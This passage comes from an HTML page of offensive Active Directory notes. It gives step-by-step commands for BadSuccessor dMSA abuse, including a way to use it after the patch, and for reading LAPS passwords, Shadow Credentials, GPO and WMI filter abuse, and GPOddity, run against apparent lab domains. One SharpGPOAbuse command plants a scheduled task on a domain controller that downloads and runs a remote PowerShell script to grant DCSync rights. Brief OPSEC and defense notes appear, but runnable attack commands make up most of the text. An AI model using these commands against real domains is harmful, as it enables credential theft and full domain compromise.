+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SharpSuccessor.exe add /impersonate:DMSAManager /path:&quot;OU=DMSAHolder,DC=us,DC=techcorp,DC=local&quot; /account:studentuser1 /name:attacker_dMSA</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>/impersonate</code> = the user to impersonate (an admin), <code>/path</code> = the OU where you hold CreateChild, <code>/account</code> = your current account, <code>/name</code> = the name of the new dMSA.</p>
+<h3 id="AD-Privilege-Escalation-s25">4.3 Request the TGT with Rubeus <a class="anchor" href="#AD-Privilege-Escalation-s25" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Rubeus.exe tgtdeleg /nowrap
+Rubeus.exe asktgs /targetuser:attacker_dmsa$ /service:krbtgt/US.TECHCORP.LOCAL /opsec /dmsa /nowrap /ptt /ticket:doIFTDCCB...</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s26">4.4 After the patch (12 August 2025) <a class="anchor" href="#AD-Privilege-Escalation-s26" aria-label="Link to this section">#</a></h3>
+<p class="k k-note"><strong>If you still want to use it after the patch</strong>, you also need write access to the target account to set the two extra attributes:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Set-DomainObject -Identity DMSAManager -Set @{'msDS-SupersededManagedAccountLink'='CN=attacker_dMSA,OU=DMSAHolder,DC=us,DC=techcorp,DC=local'} -Verbose
+Set-DomainObject -Identity DMSAManager -Set @{'msDS-SupersededServiceAccountState'=2} -Verbose</code></pre></div>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>New attribute the patch checks</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><code>msDS-SupersededManagedAccountLink</code></td>
+<td>Points to the dMSA that replaced it</td>
+</tr>
+<tr>
+<td><code>msDS-SupersededServiceAccountState</code></td>
+<td>The state of the replacement</td>
+</tr>
+</tbody></table></div>
+<p class="k k-opsec"><strong>Defense:</strong> Update all DCs to <strong>26100.4946+</strong> on Server 2025. Review who has CreateChild on OUs (KB5008383). <span class="sig high" role="img" aria-label="Loud"></span> Creating a dMSA and changing its attributes is noticeable if auditing is on.</p>
+<h2 id="AD-Privilege-Escalation-s27"><span class="num">5.</span> LAPS (Local Administrator Password Solution) <a class="anchor" href="#AD-Privilege-Escalation-s27" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Pennyw0rth/NetExec"><svg aria-hidden="true"><use href="#i-git"/></svg>Pennyw0rth/NetExec</a></p>
+<h3 id="AD-Privilege-Escalation-s28">The idea <a class="anchor" href="#AD-Privilege-Escalation-s28" aria-label="Link to this section">#</a></h3>
+<p><strong>LAPS</strong> stores the <strong>local Administrator</strong> password of each machine in AD and randomizes it periodically. The password is stored in <strong>clear text</strong> in an attribute of the machine object, and only users with explicit permission can read it. <strong>Abuse:</strong> if you find a user/group that can read LAPS passwords for machines → you read the local admin password and log on.</p>
+<h3 id="AD-Privilege-Escalation-s29">LAPS types <a class="anchor" href="#AD-Privilege-Escalation-s29" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Type</th>
+<th>Attributes</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Legacy LAPS</strong></td>
+<td><code>ms-Mcs-AdmPwd</code> (clear), <code>ms-Mcs-AdmPwdExpirationTime</code></td>
+</tr>
+<tr>
+<td><strong>Windows LAPS</strong> (since April 2023)</td>
+<td><code>msLAPS-Password</code>, <code>msLAPS-EncryptedPassword</code>, <code>msLAPS-EncryptedPasswordHistory</code>, <code>msLAPS-EncryptedDSRMPassword</code></td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Privilege-Escalation-s30">5.1 Discovery <a class="anchor" href="#AD-Privilege-Escalation-s30" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">machines with LAPS</bdi></span>
+Get-DomainObject -LDAPFilter '(|(msLAPS-PasswordExpirationTime=*)(msLAPS-EncryptedPassword=*)(msLAPS-Password=*)(ms-Mcs-AdmPwd=*))' | select cn
+
+<span class="c"># <bdi dir="ltr">OUs containing machines with LAPS</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs | ?{($_.ObjectAceType -like 'ms-LAPS-Password') -and ($_.ActiveDirectoryRights -match 'ReadProperty')}
+
+<span class="c"># <bdi dir="ltr">who can read the clear text passwords</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs | ?{($_.ObjectAceType -like 'ms-LAPS-Password') -and ($_.ActiveDirectoryRights -match 'ReadProperty')} | %{$_ | Add-Member NoteProperty 'IdentityName' (ConvertFrom-SID $_.SecurityIdentifier); $_} | select IdentityName</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s31">5.2 Read the password <a class="anchor" href="#AD-Privilege-Escalation-s31" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Windows LAPS module</bdi></span>
+Get-LapsADPassword -Identity us-mailmgmt -AsPlainText
+
+<span class="c"># <bdi dir="ltr">Legacy LAPS module</bdi></span>
+Import-Module AdmPwd.PS.psd1
+Get-ADOrganizationalUnit -Filter * | ForEach-Object { Find-AdmPwdExtendedRights -Identity $_.DistinguishedName } | Format-List</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">From Linux</bdi></span>
+crackmapexec ldap 192.168.56.12 -d essos.local -u jorah.mormont -p 'H0nnor!' --module laps</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s32">5.3 Log on with the password <a class="anchor" href="#AD-Privilege-Escalation-s32" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>WSMan-WinRM.exe us-mailmgmt &quot;set computername&quot; .\administrator &lt;LAPS-password&gt;</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Reading the LAPS attribute is logged if auditing is enabled on it. <span class="sig high" role="img" aria-label="Loud"></span> Logging on as local admin may be detected.</p>
+<h2 id="AD-Privilege-Escalation-s33"><span class="num">6.</span> Shadow Credentials (msDS-KeyCredentialLink) <a class="anchor" href="#AD-Privilege-Escalation-s33" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/eladshamir/Whisker"><svg aria-hidden="true"><use href="#i-git"/></svg>eladshamir/Whisker</a>
+<a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a>
+<a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Privilege-Escalation-s34">The idea <a class="anchor" href="#AD-Privilege-Escalation-s34" aria-label="Link to this section">#</a></h3>
+<p>The <strong><code>msDS-KeyCredentialLink</code></strong> attribute stores public keys for <strong>Passwordless / WHfB</strong>. If you have <strong>GenericWrite / GenericAll</strong> on a user or machine, you inject your own public key into that attribute → then authenticate through <strong>PKINIT</strong> as the target and extract its NT hash too, without knowing its password.</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[GenericWrite/GenericAll&lt;br/&gt;on the target] --&gt; B[Inject a public key into&lt;br/&gt;msDS-KeyCredentialLink]
+    B --&gt; C[Request a TGT with the certificate&lt;br/&gt;PKINIT / asktgt]
+    C --&gt; D[getcredentials → NT hash]
+    D --&gt; E[PTH / s4u]</pre></figure>
+<h3 id="AD-Privilege-Escalation-s35">Requirements <a class="anchor" href="#AD-Privilege-Escalation-s35" aria-label="Link to this section">#</a></h3>
+<ul>
+<li><strong>AD CS</strong> (or Key Trust when there is no ADCS).</li>
+<li><strong>PKINIT</strong> support and at least one DC on Server 2016+.</li>
+<li><strong>GenericWrite / GenericAll</strong> on the target object (or membership in Key Admins / Enterprise Key Admins).</li>
+</ul>
+<h3 id="AD-Privilege-Escalation-s36">6.1 Windows (Whisker + Rubeus) <a class="anchor" href="#AD-Privilege-Escalation-s36" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">confirm the permission</bdi></span>
+Find-InterestingDomainAcl -ResolveGUIDs | ?{$_.IdentityReferenceName -match &quot;StudentUsers&quot;}
+
+<span class="c"># <bdi dir="ltr">add the Shadow Credential</bdi></span>
+Whisker.exe add /target:supportXuser
+
+<span class="c"># <bdi dir="ltr">request a TGT with the certificate and extract the hash</bdi></span>
+Rubeus.exe asktgt /user:supportXuser /certificate:MIIJuAIB... /password:&quot;1OT0qA...&quot; /domain:us.techcorp.local /dc:US-DC.us.techcorp.local /getcredentials /show /nowrap</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s37">6.2 Targeting a machine (Computer Object) + S4U <a class="anchor" href="#AD-Privilege-Escalation-s37" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Whisker.exe add /target:us-helpdesk$
+Rubeus.exe asktgt /user:us-helpdesk$ /certificate:MIIJ0A... /password:&quot;ViGFoZ...&quot; /domain:us.techcorp.local /dc:US-DC.us.techcorp.local /getcredentials /show
+<span class="c"># <bdi dir="ltr">impersonate an admin on the machine</bdi></span>
+Rubeus.exe s4u /dc:us-dc.us.techcorp.local /ticket:doIGkD... /impersonateuser:administrator /ptt /self /altservice:cifs/us-helpdesk</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s38">6.3 Linux (Certipy) <a class="anchor" href="#AD-Privilege-Escalation-s38" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>certipy shadow auto -u khal.drogo@essos.local -p 'horse' -account 'viserys.targaryen'
+certipy shadow auto -u viserys.targaryen@essos.local -hashes 'd96a55df...' -account 'jorah.mormont'</code></pre></div>
+<p class="k k-note"><strong>ACL chain:</strong> if <code>khal</code> has GenericWrite on <code>viserys</code>, and <code>viserys</code> has GenericWrite on <code>jorah</code> → you can hop between them with Shadow Credentials step by step.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Changes to <code>msDS-KeyCredentialLink</code> are logged (Event 5136). Clean, because it uses legitimate PKINIT.</p>
+<h2 id="AD-Privilege-Escalation-s39"><span class="num">7.</span> GPO Abuse through AD Sites <a class="anchor" href="#AD-Privilege-Escalation-s39" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/FSecureLABS/SharpGPOAbuse"><svg aria-hidden="true"><use href="#i-git"/></svg>FSecureLABS/SharpGPOAbuse</a></p>
+<h3 id="AD-Privilege-Escalation-s40">The idea <a class="anchor" href="#AD-Privilege-Escalation-s40" aria-label="Link to this section">#</a></h3>
+<p>An <strong>AD Site</strong> is a logical representation of the physical network (subnets + DCs + replication). You can <strong>link a GPO to a whole Site</strong>. If you find <strong>GenericWrite on a GPO linked to a Site containing a DC</strong> → you edit the GPO to add a scheduled task that runs on the DC and gives you DCSync.</p>
+<h3 id="AD-Privilege-Escalation-s41">7.1 Discovery <a class="anchor" href="#AD-Privilege-Escalation-s41" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the Sites and the GPOs linked to them</bdi></span>
+Import-Module ActiveDirectory.psd1
+Get-ADReplicationSite -Server eu.local
+Get-ADReplicationSite -Server eu.local -Properties gpLink
+
+<span class="c"># <bdi dir="ltr">the subnet and the machines in it</bdi></span>
+Get-ADReplicationSubnet -Server eu.local -Filter *
+Get-ADComputer -Server eu.local -Filter * -Properties IPv4Address | ?{$_.IPv4Address -like &quot;192.168.12.*&quot;} | select Name, IPv4Address
+
+<span class="c"># <bdi dir="ltr">interesting ACLs on the GPO</bdi></span>
+Find-InterestingDomainAcl -Domain eu.local -SearchBase &quot;CN={GUID},CN=Policies,CN=System,DC=eu,DC=local&quot; -ResolveGUIDs | ?{$_.IdentityReferenceName -match 'storagesvc'}</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s42">7.2 Exploitation: SharpGPOAbuse <a class="anchor" href="#AD-Privilege-Escalation-s42" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>SharpGPOAbuse.exe --AddComputerTask --TaskName 'Svc' --Author techsys\admin --Command &quot;cmd.exe&quot; --Arguments &quot;/c powershell.exe -nop -w hidden -c \&quot;IEX ((new-object net.webclient).downloadstring('http://192.168.100.10/adddcsync.ps1'))\&quot;&quot; --GPOName TECHSYS-DC-SITE --Domain techsys.corp --DomainController sys-dc.techsys.corp --Force</code></pre></div>
+<p class="k k-note"><strong>Next:</strong> wait for <code>gpupdate</code> on the DC (or force it), the script will give <code>storagesvc</code> DCSync rights, and then:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">request a new ticket and run DCSync</bdi></span>
+Get-ADReplAccount -SamAccountName administrator -Server eu-dc.eu.local</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Editing a GPO + a scheduled task on a DC = very loud. DCSync is detected by MDI.</p>
+<h2 id="AD-Privilege-Escalation-s43"><span class="num">8.</span> WMI Filters Abuse <a class="anchor" href="#AD-Privilege-Escalation-s43" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<h3 id="AD-Privilege-Escalation-s44">The idea <a class="anchor" href="#AD-Privilege-Escalation-s44" aria-label="Link to this section">#</a></h3>
+<p>A <strong>WMI Filter</strong> is linked to a GPO to decide which machines the GPO applies to (a WMI condition). If you have <strong>WriteProperty on the WMI Filter</strong>, you can <strong>change the condition</strong> to widen (or narrow) the machines the GPO applies to → steering a policy to machines it was never meant for.</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[WriteProperty on the WMI Filter] --&gt; B[Change the WQL condition]
+    B --&gt; C[The GPO applies to new machines&lt;br/&gt;based on the condition you wrote]
+    C --&gt; D[Execution/escalation on those machines]</pre></figure>
+<figure><img src="../images/wmi-filter-abuse.svg" alt="WMI Filter Abuse: steering the GPO to new machines" loading="lazy" decoding="async"><figcaption>By changing the filter&#39;s WQL condition, you decide which machines satisfy it → so the GPO (which may add your user to local admins) applies to the machines you chose.</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s45">8.1 Discovery <a class="anchor" href="#AD-Privilege-Escalation-s45" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">which GPOs use a WMI filter</bdi></span>
+(Get-DomainObject -SearchBase &quot;CN=Policies,CN=System,DC=us,DC=techcorp,DC=local&quot; -LDAPFilter &quot;(objectclass=groupPolicyContainer)&quot; | ?{$_.gpcwqlfilter -ne $null}).Displayname
+
+<span class="c"># <bdi dir="ltr">who can modify the WMI filter</bdi></span>
+Get-DomainObjectAcl -SearchBase &quot;CN=SOM,CN=WmiPolicy,CN=System,DC=us,DC=techcorp,DC=local&quot; -LDAPFilter &quot;(objectclass=msWMI-Som)&quot; | ?{$_.ActiveDirectoryRights -like &quot;*WriteProperty*&quot;} | %{ConvertFrom-SID $_.SecurityIdentifier}
+
+<span class="c"># <bdi dir="ltr">the contents of the WMI filter</bdi></span>
+Get-DomainObject -SearchBase &quot;CN=SOM,CN=WmiPolicy,CN=System,DC=us,DC=techcorp,DC=local&quot; -LDAPFilter &quot;(objectclass=msWMI-Som)&quot; -Properties name,mswmi-name,mswmi-parm2 | fl</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s46">8.2 The modification <a class="anchor" href="#AD-Privilege-Escalation-s46" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">change the filter's WQL condition (example: the GPO applies when Event 4625 appears with specific text in it)</bdi></span>
+Set-DomainObject -Identity &quot;{GPO-GUID}&quot; -Set @{ 'mswmi-parm2' = &quot;1;3;10;120;WQL;root\CIMv2;SELECT EventCode FROM Win32_NTLogEvent WHERE Logfile='Security' AND EventCode=4625 AND Message LIKE '%LetMeAdConnectIn%';&quot; } -Verbose</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>mswmi-parm2</code> is the WQL condition. Once changed, the GPO (which may add your user to a local admins group) applies to any machine that satisfies the condition you wrote.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Changing a WMI filter is uncommon, so it may draw attention. Monitor changes to <code>msWMI-Som</code> objects.</p>
+<h2 id="AD-Privilege-Escalation-s47"><span class="num">9.</span> GPO Abuse – GPOddity (NTLM Relay + gPCFileSysPath) <a class="anchor" href="#AD-Privilege-Escalation-s47" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/synacktiv/GPOddity"><svg aria-hidden="true"><use href="#i-git"/></svg>synacktiv/GPOddity</a>
+<a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a></p>
+<h3 id="AD-Privilege-Escalation-s48">The idea <a class="anchor" href="#AD-Privilege-Escalation-s48" aria-label="Link to this section">#</a></h3>
+<p>Every GPO has two parts: the <strong>GPC</strong> (an object in LDAP with the general settings and the <code>gPCFileSysPath</code> attribute) and the <strong>GPT</strong> (the actual files in SYSVOL: scripts, scheduled tasks, and so on). Machines read <code>gPCFileSysPath</code> to find out where to get the GPT.</p>
+<p><strong>GPOddity:</strong> if you have write access to the <strong>GPC only</strong> (in LDAP), for example through an <strong>NTLM relay</strong> of an account with <strong>WriteDACL</strong> on the GPO, you change <code>gPCFileSysPath</code> to point to <strong>your own SMB share</strong> holding a malicious GPT (a scheduled task). Machines linked to the GPO pull the policy from you and run it as <strong>SYSTEM</strong>. The advantage: <strong>no need to write to SYSVOL</strong> at all.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Pointing <code>gPCFileSysPath</code> to a path outside SYSVOL is highly abnormal (Event 5136 on the GPC), and the NTLM relay is detected by MDI. ⚠️ <strong>Restore</strong> <code>gPCFileSysPath</code> to its original value after exploitation (GPOddity does this when you stop it with Ctrl+C).</p>
+<p class="k k-defend"><strong>Protection:</strong> <strong>LDAP Signing + Channel Binding</strong> (they block relaying to LDAP/LDAPS), remove WriteDACL on GPOs from anyone outside Tier-0, and use SMB signing.</p>
+<h3 id="AD-Privilege-Escalation-s49">9.1 Editing the GPO directly (GenericAll): the AppLocker example <a class="anchor" href="#AD-Privilege-Escalation-s49" aria-label="Link to this section">#</a></h3>
+<p>If you have <strong>GenericAll / GenericWrite</strong> on the GPO itself (no relay needed), you can edit it with the ordinary <strong>GPMC</strong>:</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> The course itself says editing a GPO is <strong>not OPSEC safe</strong>, though threat actors still do it often. Any change raises the version number and is logged (Event 5136).</p>
+<h2 id="AD-Privilege-Escalation-s50">References <a class="anchor" href="#AD-Privilege-Escalation-s50" aria-label="Link to this section">#</a></h2>
+<ul>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/kerberoast.html">HackTricks – Kerberoast</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/asreproast.html">HackTricks – ASREPRoast</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/kerberoast">The Hacker Recipes – Kerberoasting</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/asreproast">The Hacker Recipes – ASREProasting</a></li>
+<li><a href="https://blog.harmj0y.net/activedirectory/roasting-as-reps/">harmj0y – Roasting AS-REPs</a></li>
+<li><a href="https://blog.xpnsec.com/kerberos-attacks-part-1/">XPN – Kerberos Attacks Part 1</a> · <a href="https://blog.xpnsec.com/kerberos-attacks-part-2/">Part 2</a></li>
+<li><a href="https://www.semperis.com/blog/new-attack-paths-as-requested-sts/">Semperis – AS-requested Service Tickets</a></li>
+<li><a href="https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory">Akamai – Abusing dMSA (BadSuccessor)</a></li>
+<li><a href="https://www.thehacker.recipes/ad/movement/dacl/read-gmsa-password">The Hacker Recipes – gMSA / GoldenGMSA</a></li>
+<li><a href="https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab">SpecterOps – Shadow Credentials</a></li>
+<li><a href="https://research.ifcr.dk/certipy-2-0-bloodhound-new-escalations-shadow-credentials-golden-certificates-and-more-34d1c26f0dc6">IFCR – Certipy 2.0 (Shadow Credentials / Golden Certificates)</a></li>
+<li><a href="https://github.com/jwardsmith/Active-Directory-Exploitation">GitHub – jwardsmith/Active-Directory-Exploitation</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="Previous and next note"><a rel="prev" href="Windows-Local-PrivEsc.html"><span>Previous</span><b dir="ltr">Windows Local PrivEsc</b></a><a rel="next" href="AD-Lateral-Movement.html"><span>Next</span><b dir="ltr">Lateral Movement</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="Search the notes"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="For example RBCD, DCSync or password" aria-label="Search the notes"><button>Close</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="Enlarged image"><form method="dialog"><button>Close</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="../assets/site.js" defer></script>
+</body>
+</html>
